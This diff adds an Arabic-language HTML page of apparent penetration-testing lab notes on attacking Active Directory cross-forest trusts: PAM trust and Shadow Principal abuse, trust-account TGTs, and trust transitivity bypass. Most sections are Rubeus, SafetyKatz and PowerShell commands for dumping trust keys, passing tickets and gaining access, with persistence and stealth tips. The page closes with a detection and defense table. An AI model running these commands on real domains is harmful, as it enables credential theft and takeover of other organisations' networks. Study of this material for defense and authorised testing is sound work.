+<li>عايز تدير الـ production <strong>من غير</strong>‏:‏ ما تعدّل جروب Administrators هناك‏،‏ أو تغيّر الـ ACLs هناك‏،‏ أو يعمل الأدمنز <strong>interactive logon</strong> على أجهزة الـ production (فالـ credentials بتاعتهم ماتتعرضش)‏.‏</li>
+<li>الحل‏:‏ <strong>Shadow Security Principals</strong>‏:‏ objects من class <code>msDS-ShadowPrincipal</code> في <code>CN=Shadow Principal Configuration,CN=Services,CN=Configuration</code> في الـ <strong>bastion</strong>‏،‏ كل واحد فيه‏:‏</li>
+</ul>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>Attribute</th>
+<th>معناه</th>
+</tr>
+</thead><tbody><tr>
+<td><code>Name</code></td>
+<td>اسم الـ Shadow Principal</td>
+</tr>
+<tr>
+<td><code>member</code></td>
+<td>يوزرز الـ <strong>bastion</strong> المربوطين بيه</td>
+</tr>
+<tr>
+<td><code>msDS-ShadowPrincipalSid</code></td>
+<td>الـ SID اللي بيمثّله في الـ <strong>production</strong> (مثلًا Enterprise Admins <code>-519</code>)</td>
+</tr>
+</tbody></table></div>
+<ul>
+<li><strong>Temporary Group Membership‏:‏</strong> عضوية بـ <strong>TTL</strong>‏؛‏ لما تخلص‏،‏ الـ TGT بتاع اليوزر بيبطل‏.‏</li>
+<li>الـ PAM trust <strong>one-way</strong> (الـ production بتثق في الـ bastion)‏،‏ وعليه <strong><code>/EnableSIDHistory:yes</code></strong> (يسمح بحقن SIDs الـ production في تذاكر الـ bastion) و <strong><code>/EnablePIMTrust:yes</code></strong> (يسمح حتى بالـ SIDs العالية زي EA ‏←‏ بيتعدّى الـ SID filtering التلقائي)‏.‏ من ناحية الـ bastion هتلاقي <code>ForestTransitive = True</code> و <code>SIDFilteringQuarantined = False</code>‏.‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">من techcorp-dc: الـ trusts + هل ليا وصول للـ bastion؟</bdi></span>
+Get-ADTrust -Filter *
+Get-ADObject -Filter {objectClass -eq &quot;foreignSecurityPrincipal&quot;} -Server bastion.local
+
+<span class="c"># <bdi dir="rtl">على bastion-dc: فيه PAM trust؟ (ForestTransitive + مش Quarantined)</bdi></span>
+$bastiondc = New-PSSession bastion-dc.bastion.local
+Invoke-Command -ScriptBlock {Get-ADTrust -Filter {(ForestTransitive -eq $True) -and (SIDFilteringQuarantined -eq $False)}} -Session $bastiondc
+
+<span class="c"># <bdi dir="rtl">مين أعضاء الـ Shadow Principals؟</bdi></span>
+Invoke-Command -ScriptBlock {Get-ADObject -SearchBase (&quot;CN=Shadow Principal Configuration,CN=Services,&quot; + (Get-ADRootDSE).configurationNamingContext) -Filter * -Properties * | select Name,member,msDS-ShadowPrincipalSid | fl} -Session $bastiondc
+
+<span class="c"># <bdi dir="rtl">كعضو في الـ Shadow Principal: ادخل الـ production مباشرة</bdi></span>
+Enter-PSSession 192.168.102.1 -Authentication NegotiateWithImplicitCredential</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">كعضو في الـ Shadow Principal (Administrator بتاع bastion): TGT في process جديد</bdi></span>
+Rubeus.exe asktgt /domain:bastion.local /user:administrator /aes256:&lt;AES256&gt; /dc:bastion-dc.bastion.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+ls \\production-dc.production.local\C$
+<span class="c"># <bdi dir="rtl">طريقة اللاب (لو الـ trust مش عليه AES): TrustedHosts <i>←</i> بعدها Enter-PSSession بالـ IP و NegotiateWithImplicitCredential (فوق)</bdi></span>
+Set-Item WSMan:\localhost\Client\TrustedHosts * -Force</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li>PowerShell Remoting و WMI بيشتغلوا بالـ <strong>implicit credentials</strong>‏.‏ الـ <strong>RDP</strong> محتاج credentials صريحة‏.‏</li>
+<li><strong>Persistence (labofapenetrationtester)‏:‏</strong> ضيف يوزر لـ <code>member</code> بتاع الـ Shadow Principal‏،‏ أو ادّي يوزر <strong>Read Members + Write Members</strong> على الـ object بس (أهدى)‏.‏</li>
+<li><strong>الكشف‏:‏</strong> الـ bastion <strong>مالوش logging افتراضي</strong> لتغييرات عضوية الـ Shadow Principals أو الـ ACLs بتاعتها‏.‏ في الـ production هتشوف 4624 و 4672 و 4634 بس‏،‏ وشكلها زي إدارة عادية‏.‏</li>
+</ul>
+<h2 id="AD-Trusts-Cross-Forest-s27"><span class="num">7‏.‏</span> Trusting ‏←‏ Trusted بحساب الـ Trust (عكس الاتجاه) <a class="anchor" href="#AD-Trusts-Cross-Forest-s27" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> حساب الـ trust بتاع الدومين <strong>الـ trusting</strong> (مثلًا <code>PRODUCTION$</code>) هو <strong>عضو في Domain Users</strong> في الدومين الـ <strong>trusted</strong> — وده <strong>إعداد افتراضي</strong>‏.‏ يعني لو معاك الـ trust key تقدر تاخد <strong>TGT كـ Domain User</strong> في الـ forest التانية — <strong>عكس اتجاه الـ access الطبيعي</strong>‏.‏</p>
+<p><strong>Domain User في الـ forest التانية يقدر‏:‏</strong> Enumeration‏،‏ إنشاء DNS records‏،‏ إضافة أجهزة للدومين‏،‏ استغلال certificate templates ضعيفة‏،‏ Kerberoasting / AS-REP Roasting..‏.‏</p>
+<figure><img src="images/diag-trust-account.png" alt="Trusting ← Trusted بحساب الـ trust" width="1500" height="530" loading="lazy" decoding="async"><figcaption>(1) <code>lsadump::trust /patch</code> على DC الـ trusting ‏←‏ مفتاح الـ [Out] ‏←‏ (2-3) TGT كـ <code>PRODUCTION$</code> في <code>bastion.local</code> (عضو في Domain Users) ‏←‏ (4) كل اللي يقدر يعمله domain user‏:‏ enumeration و SYSVOL و DNS و Kerberoast و templates‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;      <span class="c"> # <bdi dir="rtl">على production-dc: المفتاح [Out] لـ bastion</bdi></span>
+Rubeus.exe asktgt /user:PRODUCTION$ /domain:BASTION.LOCAL /aes256:&lt;aes256 key&gt; /dc:Bastion-DC.BASTION.LOCAL /ptt
+ls \\bastion-dc.bastion.local\SYSVOL</code></pre></div>
+<h2 id="AD-Trusts-Cross-Forest-s28"><span class="num">8‏.‏</span> استغلال الـ Trust Transitivity <a class="anchor" href="#AD-Trusts-Cross-Forest-s28" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ <strong>external trust bidirectional non-transitive</strong> المفروض ميسمحش لـ <code>eu.local</code> يوصل لـ <code>techcorp.local</code> (الـ root)‏.‏ بس الـ referral TGTs متشفّرة بالـ trust keys اللي موجودة على DCs الطرفين ‏←‏ تقدر &quot;<strong>تنزل</strong>&quot; في <code>us.techcorp.local</code> كخدمة (service realm) وتاخد <strong>TGT محلي</strong> هناك‏،‏ وبعدين تستخدمه للـ trust التاني (child ↔ root – transitive)‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) TGT لـ eu\administrator</bdi></span>
+Rubeus.exe asktgt /user:Administrator /domain:eu.local /aes256:&lt;AES&gt; /nowrap
+<span class="c"># <bdi dir="rtl">2) referral TGT لـ us.techcorp.local (الـ external trust)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/us.techcorp.local /dc:eu-dc.eu.local /nowrap /ticket:&lt;TGT&gt;
+<span class="c"># <bdi dir="rtl">3) &quot;local&quot; TGT في us.techcorp.local (service realm = us.techcorp.local)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/us.techcorp.local /dc:us-dc.us.techcorp.local /targetdomain:us.techcorp.local /nowrap /ticket:&lt;referral TGT&gt;
+<span class="c"># <bdi dir="rtl">4) referral TGT لـ techcorp.local (child <i>←</i> root)</bdi></span>
+Rubeus.exe asktgs /service:krbtgt/techcorp.local /dc:us-dc.us.techcorp.local /targetdomain:us.techcorp.local /nowrap /ticket:&lt;local TGT&gt;
+<span class="c"># <bdi dir="rtl">5) TGS لأي خدمة في الـ root</bdi></span>
+Rubeus.exe asktgs /service:cifs/techcorp-dc.techcorp.local /dc:techcorp-dc.techcorp.local /nowrap /ptt /ticket:&lt;referral TGT&gt;</code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> كلها طلبات Kerberos <strong>حقيقية</strong> (مفيش تزوير) — صعبة الكشف‏.‏</p>
+<h2 id="AD-Trusts-Cross-Forest-s29">الكشف والحماية <a class="anchor" href="#AD-Trusts-Cross-Forest-s29" aria-label="لينك القسم ده">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الهجوم</th>
+<th>الكشف</th>
+<th>الحماية</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>SID History (child ‏→‏ root)</strong></td>
+<td>MDI &quot;Suspicious SID History&quot;‏،‏ 4769 بـ ExtraSids غريبة</td>
+<td>اعتبر <strong>كل DCs الـ forest = Tier 0</strong>‏،‏ الـ forest هو الـ boundary</td>
+</tr>
+<tr>
+<td><strong>Trust key abuse</strong></td>
+<td>استخراج TDO / <code>lsadump::trust</code>‏،‏ referral TGTs غريبة</td>
+<td>دوّر مفاتيح الـ trusts‏،‏ راقب DCSync على حسابات <code>$</code> الـ trust</td>
+</tr>
+<tr>
+<td><strong>External / Forest trusts</strong></td>
+<td>SIDs من forest تانية في PACs</td>
+<td>سيب <strong>SID Filtering</strong> شغال (ماتفعّلش <code>/enablesidhistory</code>)‏،‏ <strong>Selective Authentication</strong></td>
+</tr>
+<tr>
+<td><strong>Cross-forest RBCD</strong></td>
+<td>4741 (جهاز جديد بحساب trust)‏،‏ 5136</td>
+<td><code>MachineAccountQuota = 0</code>‏،‏ راجع ACLs اللي فيها SIDs خارجية</td>
+</tr>
+<tr>
+<td><strong>FSPs / ACLs</strong></td>
+<td>— (enumeration)</td>
+<td>نضّف الـ FSPs والـ ACLs الخارجية دوريًا</td>
+</tr>
+<tr>
+<td><strong>PAM trust</strong></td>
+<td>logons من Shadow Principals</td>
+<td>احمِ الـ Bastion كـ Tier-0 فعلًا‏،‏ راقب عضوية Shadow Principals</td>
+</tr>
+<tr>
+<td><strong>Trust account</strong></td>
+<td>logons بحساب <code>TRUSTING$</code></td>
+<td>Selective Authentication على الـ trust</td>
+</tr>
+</tbody></table></div>
+<p>| <strong>Unconstrained + coercion عبر forest</strong> (harmj0y) | TGT لحساب DC من forest تانية على سيرفر Unconstrained | <code>netdom trust ... /EnableTGTDelegation:No</code> (مقفول افتراضيًا من تحديثات يوليو 2019 – KB4490425‏؛‏ بيتفتح بالـ flag <code>0x800</code>)‏،‏ <strong>Selective Authentication</strong>‏،‏ اقفل Spooler على الـ DCs |
+| <strong>Cross-forest AD CS</strong> | 4886/4887 بـ UPN مختلف عن الطالب | راجع الـ templates على أي CA متوثّق فيه من forests تانية‏،‏ strong mapping (KB5014754) |
+| <strong>Forest trust transitivity bypass</strong> | Event 4675 | الـ patch بتاع فبراير 2020 (CVE-2020-0665) |</p>
+<h2 id="AD-Trusts-Cross-Forest-s30">المراجع <a class="anchor" href="#AD-Trusts-Cross-Forest-s30" aria-label="لينك القسم ده">#</a></h2>
+<ul>
+<li><p><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/sid-history-injection.html">HackTricks – SID-History Injection</a></p>
+</li>
+<li><p><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/external-forest-domain-oneway-inbound.html">HackTricks – External Forest Domain (One-Way)</a></p>
+</li>
+<li><p><a href="https://www.thehacker.recipes/ad/movement/trusts/">The Hacker Recipes – Trusts</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280">Microsoft – MS-PAC SID Filtering and Claims Transformation</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/microsoft-identity-manager/pam/privileged-identity-management-for-active-directory-domain-services">Microsoft – Privileged Access Management for AD DS (PAM / Shadow Principals)</a></p>
+</li>
+<li><p><a href="https://dirkjanm.io/active-directory-forest-trusts-part-one-how-does-sid-filtering-work/">dirkjanm – Forest trusts part 1‏:‏ how does SID filtering work</a></p>
+</li>
+<li><p><a href="https://dirkjanm.io/active-directory-forest-trusts-part-two-trust-transitivity/">dirkjanm – Forest trusts part 2‏:‏ trust transitivity and a trust bypass (CVE-2020-0665)</a></p>
+</li>
+<li><p><a href="https://blog.harmj0y.net/redteaming/a-guide-to-attacking-domain-trusts/">harmj0y – A Guide to Attacking Domain Trusts</a></p>
+</li>
+<li><p><a href="https://blog.harmj0y.net/redteaming/not-a-security-boundary-breaking-forest-trusts/">harmj0y – Not A Security Boundary‏:‏ Breaking Forest Trusts</a></p>
+</li>
+<li><p><a href="https://www.labofapenetrationtester.com/2019/04/abusing-PAM.html">labofapenetrationtester – How NOT to use the PAM trust</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/e9a2d23c-c31e-4a6f-88a0-6646fdb51a3c">Microsoft – MS-ADTS trustAttributes</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/5aa09c90-c5db-4e97-98d0-b7cdd6bc1bfe">Microsoft – Foreign Security Principals (MS-ADTS)</a></p>
+</li>
+<li><p><a href="https://blog.deephacking.tech/en/posts/active-directory-groups/">DeepHacking – Active Directory Groups</a></p>
+</li>
+<li><p><a href="https://theitbros.com/active-directory-groups/">TheITBros – Active Directory Groups</a></p>
+</li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="AD-Domain-Persistence.html"><span>اللي قبلها</span><b dir="ltr">Domain Persistence</b></a><a rel="next" href="AD-Operational-Tips.html"><span>اللي بعدها</span><b dir="ltr">Operational Tips</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
